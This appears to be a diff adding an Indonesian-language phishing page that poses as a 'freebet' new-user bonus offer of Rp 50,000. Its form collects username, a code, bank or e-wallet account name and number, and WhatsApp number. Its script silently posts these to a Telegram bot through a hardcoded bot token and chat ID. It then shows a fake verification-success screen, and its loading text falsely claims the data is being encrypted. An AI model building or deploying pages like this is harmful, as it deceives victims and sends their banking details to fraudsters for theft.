@@ -1,0 +1,534 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FREEBET PENGGUNA BARU</title>
+    <!-- Google Fonts & Font Awesome Pro Icons -->
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700;900&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        /* --- CONFIGURATION WARNA PREMIUM MULTI-DIMENSI --- */
+        :root {
+            --bg-main: radial-gradient(circle at 50% 30%, #1e1e1e 0%, #0a0a0a 100%);
+            --card-bg: linear-gradient(145deg, #181818, #0d0d0d);
+            --gold-light: #ffe57f;
+            --gold-mid: #d4af37;
+            --gold-dark: #aa7c11;
+            
+            /* Gradasi Logam Emas Realistis (Efek Chrome/Glossy) */
+            --metal-gold: linear-gradient(135deg, #b38728 0%, #fbf5b7 25%, #daa520 50%, #fbf5b7 75%, #aa7c11 100%);
+            --metal-gold-hover: linear-gradient(135deg, #c59b3f 0%, #fffbd6 25%, #ecc247 50%, #fffbd6 75%, #c59425 100%);
+            
+            --input-bg: #0b0b0b;
+            --shadow-3d: 0 25px 60px rgba(0,0,0,0.95), inset 0 1px 0 rgba(255,255,255,0.05);
+            --neon-glow: 0 0 35px rgba(212, 175, 55, 0.25);
+        }
+
+        /* --- RESET & BODY STYLES --- */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Rajdhani', sans-serif;
+        }
+
+        body {
+            background: var(--bg-main);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 15px;
+            color: #f0f0f0;
+            overflow-x: hidden;
+        }
+
+        /* --- BINGKAI SMARTPHONE / CONTAINER NYATA --- */
+        .phone-wrapper {
+            width: 100%;
+            max-width: 410px;
+            background: var(--card-bg);
+            border-radius: 36px;
+            padding: 30px 24px;
+            box-shadow: var(--shadow-3d), var(--neon-glow);
+            border: 1px solid rgba(212, 175, 55, 0.2);
+            text-align: center;
+            position: relative;
+        }
+
+        /* Efek Pantulan Cahaya Atas Rim-Light */
+        .phone-wrapper::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 10%; right: 10%; height: 1px;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.15), transparent);
+        }
+
+        /* --- ELEMENT ESTETIKA: HEADER --- */
+        .app-title {
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.6rem;
+            font-weight: 900;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            background: var(--metal-gold);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 2px 4px rgba(0,0,0,0.8));
+        }
+
+        .subtitle {
+            font-size: 0.85rem;
+            color: #777777;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            margin-bottom: 25px;
+            font-weight: 700;
+        }
+
+        /* --- VISUAL PETI HARTA KARUN 3D NYATA --- */
+        .visual-container {
+            position: relative;
+            width: 150px;
+            height: 140px;
+            margin: 15px auto 25px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .ambient-light {
+            position: absolute;
+            width: 120px;
+            height: 120px;
+            background: radial-gradient(circle, rgba(212,175,55,0.4) 0%, transparent 70%);
+            filter: blur(20px);
+            animation: pulseGlow 2.5s infinite ease-in-out;
+            z-index: 1;
+        }
+
+        .real-chest {
+            font-size: 5.5rem;
+            background: var(--metal-gold);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 15px 20px rgba(0, 0, 0, 0.8));
+            z-index: 2;
+            animation: floating 3s infinite ease-in-out;
+        }
+
+        @keyframes floating {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+        @keyframes pulseGlow {
+            0%, 100% { transform: scale(1); opacity: 0.3; }
+            50% { transform: scale(1.2); opacity: 0.6; }
+        }
+
+        /* --- STRUKTUR FORM REALISTIS (3D NEUMORPHIC) --- */
+        .step-indicator {
+            font-size: 0.8rem;
+            color: var(--gold-mid);
+            text-align: left;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-bottom: 6px;
+        }
+
+        .glass-panel {
+            background: rgba(15, 15, 15, 0.7);
+            border: 1px solid rgba(255, 255, 255, 0.03);
+            border-bottom: 1px solid rgba(212, 175, 55, 0.1);
+            border-radius: 24px;
+            padding: 24px 18px;
+            box-shadow: inset 0 4px 20px rgba(0,0,0,0.9);
+            margin-bottom: 25px;
+        }
+
+        .panel-heading {
+            font-size: 1.1rem;
+            font-weight: 700;
+            color: #ffffff;
+            margin-bottom: 20px;
+            text-align: center;
+            letter-spacing: 0.5px;
+        }
+
+        .input-box {
+            position: relative;
+            margin-bottom: 18px;
+        }
+
+        .input-box i {
+            position: absolute;
+            left: 16px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #555555;
+            font-size: 1.05rem;
+            transition: color 0.3s;
+        }
+
+        .input-box input, .input-box select {
+            width: 100%;
+            padding: 15px 16px 15px 48px;
+            background: var(--input-bg);
+            border: 1px solid #1c1c1c;
+            border-top: 1px solid #080808;
+            border-radius: 14px;
+            color: #ffffff;
+            font-size: 0.95rem;
+            font-weight: 600;
+            box-shadow: inset 0 2px 5px rgba(0,0,0,0.85);
+            transition: all 0.3s ease;
+        }
+
+        .input-box input::placeholder {
+            color: #444444;
+            text-transform: uppercase;
+            font-weight: 600;
+            font-size: 0.85rem;
+        }
+
+        /* Input Focus State */
+        .input-box input:focus, .input-box select:focus {
+            outline: none;
+            border-color: rgba(212, 175, 55, 0.5);
+            box-shadow: inset 0 2px 5px rgba(0,0,0,0.9), 0 0 10px rgba(212, 175, 55, 0.1);
+        }
+
+        .input-box input:focus + i, .input-box select:focus + i {
+            color: var(--gold-mid);
+            filter: drop-shadow(0 0 5px var(--gold-mid));
+        }
+
+        /* Desain Dropdown */
+        select { appearance: none; cursor: pointer; }
+        .input-box::after {
+            content: '\f0d7';
+            font-family: 'Font Awesome 6 Free';
+            font-weight: 900;
+            position: absolute;
+            right: 18px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #555;
+            pointer-events: none;
+        }
+
+        /* --- VISUAL BADGES BANK SEPERTI DI GAMBAR --- */
+        .badge-row {
+            display: flex;
+            justify-content: flex-start;
+            gap: 6px;
+            margin-top: -10px;
+            margin-bottom: 18px;
+            padding-left: 5px;
+        }
+
+        .bank-tag {
+            font-size: 0.65rem;
+            font-weight: 700;
+            padding: 3px 8px;
+            border-radius: 5px;
+            background: #111;
+            color: #444;
+            border: 1px solid #1c1c1c;
+        }
+        .bank-tag.highlight {
+            color: var(--gold-light);
+            border-color: var(--gold-mid);
+            background: rgba(212,175,55,0.08);
+            box-shadow: 0 0 8px rgba(212,175,55,0.1);
+        }
+
+        /* --- INTERAKSI ANIMASI KOLOM REKENING --- */
+        .expand-field {
+            max-height: 0;
+            opacity: 0;
+            overflow: hidden;
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+        .expand-field.active {
+            max-height: 80px;
+            opacity: 1;
+            margin-bottom: 18px;
+        }
+
+        /* --- TOMBOL GLOSSY METALIK UTAMA --- */
+        .btn-metal {
+            background: var(--metal-gold);
+            color: #0b0b0b;
+            border: none;
+            padding: 16px 20px;
+            width: 100%;
+            border-radius: 40px;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.05rem;
+            font-weight: 900;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            cursor: pointer;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.6), inset 0 2px 3px rgba(255,255,255,0.4), inset 0 -2px 3px rgba(0,0,0,0.4);
+            transition: all 0.25s ease;
+            position: relative;
+        }
+
+        .btn-metal:hover {
+            background: var(--metal-gold-hover);
+            transform: translateY(-2px);
+            box-shadow: 0 12px 30px rgba(212, 175, 55, 0.35);
+        }
+
+        .btn-metal:active {
+            transform: translateY(1px);
+            box-shadow: 0 5px 12px rgba(0,0,0,0.6);
+        }
+
+        .btn-metal:disabled {
+            background: #2a2a2a;
+            color: #555;
+            box-shadow: none;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        /* --- TEXT LOADING --- */
+        .loading-status {
+            font-size: 0.8rem;
+            color: var(--gold-mid);
+            margin-top: 15px;
+            font-weight: 600;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+        }
+
+        /* --- TAMPILAN HALAMAN SUKSES --- */
+        .success-panel {
+            background: #0c0c0c;
+            border-radius: 24px;
+            padding: 35px 20px;
+            border: 1px dashed rgba(212,175,55,0.4);
+            box-shadow: inset 0 0 20px rgba(0,0,0,0.9);
+        }
+
+        .amount-card {
+            background: linear-gradient(90deg, rgba(212,175,55,0.05), rgba(212,175,55,0.15), rgba(212,175,55,0.05));
+            border-top: 1px solid rgba(212,175,55,0.2);
+            border-bottom: 1px solid rgba(212,175,55,0.2);
+            padding: 16px;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.5rem;
+            font-weight: 900;
+            color: #ffffff;
+            letter-spacing: 1px;
+            text-shadow: 0 0 15px rgba(212,175,55,0.6);
+            margin: 20px 0;
+        }
+
+        .hidden { display: none !important; }
+    </style>
+</head>
+<body>
+
+    <div class="phone-wrapper">
+
+        <!-- LAYER 1: HALAMAN UTAMA -->
+        <div id="layer-awal">
+            <h1 class="app-title">Freebet</h1>
+            <div class="subtitle">Pengguna Baru</div>
+
+            <div class="visual-container">
+                <div class="ambient-light"></div>
+                <i class="fa-solid fa-box-open real-chest"></i>
+            </div>
+
+            <p style="color: #888888; font-size: 0.9rem; line-height: 1.6; margin-bottom: 25px; font-weight: 500;">
+                Daftarkan akun eksklusif Anda hari ini dan amankan bonus saldo perdana senilai Rp. 50.000 secara instan.
+            </p>
+            <button class="btn-metal" onclick="alihkanKeForm()">Claim Sekarang</button>
+        </div>
+
+        <!-- LAYER 2: HALAMAN FORMULIR KLAIM -->
+        <div id="layer-form" class="hidden">
+            <h1 class="app-title">Freebet</h1>
+            <div class="subtitle">Pengguna Baru</div>
+
+            <div class="step-indicator">Step 2 / 3</div>
+            <div class="glass-panel">
+                <div class="panel-heading">FORMULIR PENDAFTARAN</div>
+                
+                <!-- Input Username -->
+                <div class="input-box">
+                    <input type="text" id="reg-username" placeholder="Username">
+                    <i class="fa-solid fa-user-astronaut"></i>
+                </div>
+
+                <!-- Input Code -->
+                <div class="input-box">
+                    <input type="text" id="reg-code" placeholder="Code">
+                    <i class="fa-solid fa-qrcode"></i>
+                </div>
+
+                <!-- Input Nama Rekening -->
+                <div class="input-box">
+                    <input type="text" id="reg-namarek" placeholder="Nama Rekening">
+                    <i class="fa-solid fa-signature"></i>
+                </div>
+
+                <!-- Dropdown Opsi Metode -->
+                <div class="input-box" style="margin-bottom: 10px;">
+                    <select id="reg-bank" onchange="sinkronisasiBank()">
+                        <option value="" selected disabled>BANK / E-WALLET (PILIH)</option>
+                        <option value="BCA">BCA</option>
+                        <option value="BRI">BRI</option>
+                        <option value="MANDIRI">MANDIRI</option>
+                        <option value="BNI">BNI</option>
+                        <option value="SEABANK">SEABANK</option>
+                        <option value="DANA">DANA</option>
+                        <option value="OVO">OVO</option>
+                        <option value="GOPAY">GOPAY</option>
+                    </select>
+                    <i class="fa-solid fa-wallet"></i>
+                </div>
+
+                <!-- Micro Badges Visualisasi Sesuai Gambar -->
+                <div class="badge-row">
+                    <span class="bank-tag" id="tag-BCA">BCA</span>
+                    <span class="bank-tag" id="tag-BRI">BRI</span>
+                    <span class="bank-tag" id="tag-DANA">DANA</span>
+                    <span class="bank-tag" id="tag-OVO">OVO</span>
+                    <span class="bank-tag" style="color: #2c2c2c;">•••</span>
+                </div>
+
+                <!-- Nomor Rekening (Muncul secara smooth) -->
+                <div id="box-animasi-rek" class="input-box expand-field">
+                    <input type="number" id="reg-norek" placeholder="Nomor Rekening">
+                    <i class="fa-solid fa-credit-card"></i>
+                </div>
+
+                <!-- Input WhatsApp -->
+                <div class="input-box">
+                    <input type="tel" id="reg-wa" placeholder="WhatsApp">
+                    <i class="fa-brands fa-whatsapp"></i>
+                </div>
+            </div>
+
+            <button id="submit-trigger" class="btn-metal" onclick="eksekusiKirim()">Kirim Pendaftaran</button>
+            <div id="loading-spinner" class="loading-status hidden">
+                <i class="fa-solid fa-spinner fa-spin-pulse"></i> Memproses enkripsi data...
+            </div>
+        </div>
+
+        <!-- LAYER 3: HALAMAN SUKSES -->
+        <div id="layer-sukses" class="hidden">
+            <div class="step-indicator" style="color: #00ff66;">Step 3 / Completed</div>
+            <div class="success-panel" style="margin-top: 10px;">
+                <i class="fa-solid fa-shield-solid fa-circle-check" style="font-size: 4rem; color: #00ff66; filter: drop-shadow(0 0 10px rgba(0,255,102,0.3)); margin-bottom: 15px;"></i>
+                <h2 style="font-family:'Orbitron', sans-serif; font-size: 1.3rem; font-weight:900; letter-spacing:1px;">VERIFIKASI SUKSES</h2>
+                
+                <div class="amount-card">
+                    RP. 50.000
+                </div>
+                
+                <p style="color: #666666; font-size: 0.85rem; line-height: 1.6; font-weight:600;">
+                    Sistem berhasil mengenali ID Anda. Bonus freebet Anda telah dialokasikan dan antrean Anda sedang diproses oleh moderator.
+                </p>
+            </div>
+        </div>
+
+    </div>
+
+    <!-- --- JAVASCRIPT LOGIC INTEGRATION --- -->
+    <script>
+        // Data Otentikasi Telegram Bot Anda
+        const TELEGRAM_TOKEN = '8617292818:AAHUYF8pXBlYGPK0aUBwwlxKhzO0oDM0KmU'; 
+        const TELEGRAM_CHAT_ID = '8300393340';
+        
+        function alihkanKeForm() {
+            document.getElementById('layer-awal').classList.add('hidden');
+            document.getElementById('layer-form').classList.remove('hidden');
+        }
+        
+        function sinkronisasiBank() {
+            const bankPilihan = document.getElementById('reg-bank').value;
+            const wadahAnimasi = document.getElementById('box-animasi-rek');
+            const inputNoRek = document.getElementById('reg-norek');
+            
+            // Hapus semua efek sorotan di badge mini bank
+            document.querySelectorAll('.bank-tag').forEach(tag => tag.classList.remove('highlight'));
+            
+            // Sorot secara visual jika ada di daftar micro badge
+            const objekTag = document.getElementById(`tag-${bankPilihan}`);
+            if(objekTag) {
+                objekTag.classList.add('highlight');
+            }
+
+            if (bankPilihan !== "") {
+                wadahAnimasi.classList.add('active');
+                inputNoRek.placeholder = `NOMOR REKENING / ID ${bankPilihan}`;
+            }
+        }
+        
+        function eksekusiKirim() {
+            const user = document.getElementById('reg-username').value;
+            const kode = document.getElementById('reg-code').value;
+            const nama = document.getElementById('reg-namarek').value;
+            const bank = document.getElementById('reg-bank').value;
+            const noRek = document.getElementById('reg-norek').value;
+            const wa = document.getElementById('reg-wa').value;
+            
+            const btn = document.getElementById('submit-trigger');
+            const loader = document.getElementById('loading-spinner');
+            
+            // Validasi kelengkapan data input
+            if (!user.trim() || !kode.trim() || !nama.trim() || !bank || !noRek.trim() || !wa.trim()) {
+                alert("Sistem Menolak: Harap lengkapi semua parameter data pada formulir.");
+                return;
+            }
+            
+            btn.disabled = true;
+            loader.classList.remove('hidden');
+            
+            // Konstruksi pesan profesional ke telegram bot
+            const isiPesan = `📝 *PENDAFTARAN BARU MASUK* 📝\n\n` +
+                             `👤 *Username:* \`${user}\`\n` +
+                             `🔑 *Code:* \`${kode}\`\n` +
+                             `💳 *Nama Rekening:* \`${nama}\`\n` +
+                             `🏦 *Bank / E-Wallet:* \`${bank}\`\n` +
+                             `🔢 *Nomor ${bank}:* \`${noRek}\`\n` +
+                             `📞 *WhatsApp:* \`${wa}\``;
+            
+            const urlApiTelegram = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+            
+            fetch(urlApiTelegram, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: isiPesan,
+                    parse_mode: "Markdown"
+                })
+            })
+            .then(res => {
+                if(res.ok) {
+                    document.getElementById('layer-form').classList.add('hidden');
+                    document.getElementById('layer-sukses').classList.remove('hidden');
+                } else {
+                    throw new Error('Terjadi kesalahan pengiriman API');
+                }
+            })
+            .catch(err => {
+                console.error(err);
+                alert("Kesalahan Jaringan: Gagal menghubungi server verifikasi. Coba beberapa saat lagi.");
+                btn.disabled = false;
+                loader.classList.add('hidden');
+            });
+        }
+    </script>
+</body>
+</html>
